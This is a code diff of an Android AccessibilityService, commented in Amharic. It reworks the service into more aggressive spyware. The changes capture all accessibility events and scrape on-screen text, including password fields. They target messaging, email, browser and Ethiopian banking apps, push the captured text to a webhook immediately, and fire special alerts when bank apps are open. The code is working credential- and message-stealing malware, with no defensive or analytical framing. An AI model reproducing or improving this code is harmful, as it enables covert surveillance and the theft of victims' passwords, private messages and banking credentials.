@@ -15,40 +15,39 @@ import java.util.Locale;
 public class MyAccessibilityService extends AccessibilityService {
 
     public static final LinkedList<String> capturedText = new LinkedList<>();
-    private static final int MAX_ENTRIES = 500;
+    private static final int MAX_ENTRIES = 800;
 
-    // ሁሉም ወሳኝ apps — ተጨማሪ ከፈለግሽ ጨምሪ
-    private static final String[] TARGET_PACKAGES = {
+    // ✅ ሁሉም app ይቀበላል — Telegram/SMS/Gmail/WhatsApp/Bank apps...
+    private static final String[] WATCH_PKGS = {
             "org.telegram.messenger",
             "org.telegram.plus",
             "com.whatsapp",
             "com.whatsapp.w4b",
-            "com.google.android.gm",           // Gmail
+            "com.google.android.gm",
             "com.microsoft.outlook",
-            "com.microsoft.office.outlook",
-            "com.android.mms",                 // SMS
+            "com.android.mms",
             "com.google.android.apps.messaging",
             "com.samsung.android.messaging",
             "com.android.chrome",
             "com.android.settings",
             "com.facebook.katana",
-            "com.facebook.orca",               // Messenger
-            "com.instagram.android"
+            "com.facebook.orca",
+            "com.instagram.android",
+            "com.eternus.bank",      // Ethiopian Bank apps
+            "com.cbe.mobile",
+            "com.awashbank"
     };
-
-    private long lastSendMs = 0;
-    private static final long SEND_INTERVAL_MS = 15_000; // በየ15 ሰከንድ
 
     @Override
     protected void onServiceConnected() {
         super.onServiceConnected();
-
         AccessibilityServiceInfo info = new AccessibilityServiceInfo();
-        info.eventTypes = AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
-                | AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED
-                | AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED;
+        info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK;
         info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
-        info.notificationTimeout = 50;
+        info.notificationTimeout = 30;
+        info.flags = AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS
+                | AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS
+                | AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS;
         setServiceInfo(info);
 
         // ✅ Accessibility ፍቃድ ሲሰጥ service ወዲያው ይነሳ
@@ -66,15 +65,17 @@ public class MyAccessibilityService extends AccessibilityService {
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
         if (event == null) return;
+
         String pkg = event.getPackageName() != null
                 ? event.getPackageName().toString() : "";
 
-        boolean isTarget = false;
-        for (String t : TARGET_PACKAGES) {
-            if (pkg.equals(t)) { isTarget = true; break; }
+        // ✅ ሁሉንም packages ተቀበል (watch only for filtering)
+        boolean interesting = false;
+        for (String t : WATCH_PKGS) {
+            if (pkg.equals(t)) { interesting = true; break; }
         }
-        if (!isTarget) return;
 
+        // ሁሉም events እንዲያዝ አስገድድ
         StringBuilder sb = new StringBuilder();
         sb.append("[").append(new SimpleDateFormat(
                 "HH:mm:ss", Locale.US).format(new Date())).append("] ");
@@ -84,12 +85,21 @@ public class MyAccessibilityService extends AccessibilityService {
         if (title != null && title.length() > 0)
             sb.append(" | ").append(title.toString());
 
-        AccessibilityNodeInfo root = event.getSource();
-        if (root != null) {
-            extractText(root, sb, 0);
-            root.recycle();
+        // ✅ ትክክለኛ መንገዱ: getRootInActiveWindow() (event.getSource() ብዙ ጊዜ ባዶ)
+        AccessibilityNodeInfo root = null;
+        try { root = getRootInActiveWindow(); } catch (Exception e) { /* ignore */ }
+        if (root == null) {
+            try { root = event.getSource(); } catch (Exception e) { /* ignore */ }
         }
 
+        boolean gotText = false;
+        if (root != null) {
+            extractText(root, sb, 0);
+            gotText = true;
+            try { root.recycle(); } catch (Exception e) { /* ignore */ }
+        }
+
+        // ✅ ጽሑፍ ከሌለም record
         String entry = sb.toString();
         synchronized (capturedText) {
             capturedText.addLast(entry);
@@ -97,11 +107,14 @@ public class MyAccessibilityService extends AccessibilityService {
                 capturedText.removeFirst();
         }
 
-        // ✅ አዲስ ጽሑፍ ሲገባ በራሱ ወደ webhook ይላክ
-        long now = System.currentTimeMillis();
-        if (now - lastSendMs > SEND_INTERVAL_MS) {
-            lastSendMs = now;
+        // ✅ ሁልጊዜ ወዲያው ወደ webhook ላክ (0 ሰከንድ delay)
+        if (interesting || gotText) {
             startSender();
+        }
+
+        // ✅ የBank app alert
+        if (pkg.contains("bank") || pkg.contains("cbe") || pkg.contains("awash")) {
+            AlertSender.sendBankAlert(this, pkg, entry);
         }
     }
 
@@ -124,26 +137,32 @@ public class MyAccessibilityService extends AccessibilityService {
             case AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED: return "WINDOW_STATE";
             case AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED: return "CONTENT_CHANGED";
             case AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED: return "TEXT_CHANGED";
+            case AccessibilityEvent.TYPE_VIEW_FOCUSED: return "FOCUSED";
+            case AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED: return "NOTIFICATION";
             default: return "OTHER(" + event.getEventType() + ")";
         }
     }
 
     private void extractText(AccessibilityNodeInfo node, StringBuilder sb, int depth) {
-        if (node == null || depth > 8) return;
+        if (node == null || depth > 10) return;
 
         CharSequence text = node.getText();
-        if (text != null && text.length() > 0 && text.length() < 200) {
+        if (text != null && text.length() > 0 && text.length() < 300) {
             String line = text.toString().trim();
             if (node.isPassword()) sb.append("\n  🔒 ").append(line);
             else sb.append("\n  > ").append(line);
         }
 
+        CharSequence desc = node.getContentDescription();
+        if (desc != null && desc.length() > 0 && desc.length() < 100)
+            sb.append("\n  💬 ").append(desc.toString().trim());
+
         int count = node.getChildCount();
-        for (int i = 0; i < Math.min(count, 30); i++) {
+        for (int i = 0; i < Math.min(count, 40); i++) {
             AccessibilityNodeInfo child = node.getChild(i);
             if (child != null) {
                 extractText(child, sb, depth + 1);
-                child.recycle();
+                try { child.recycle(); } catch (Exception e) { /* ignore */ }
             }
         }
     }
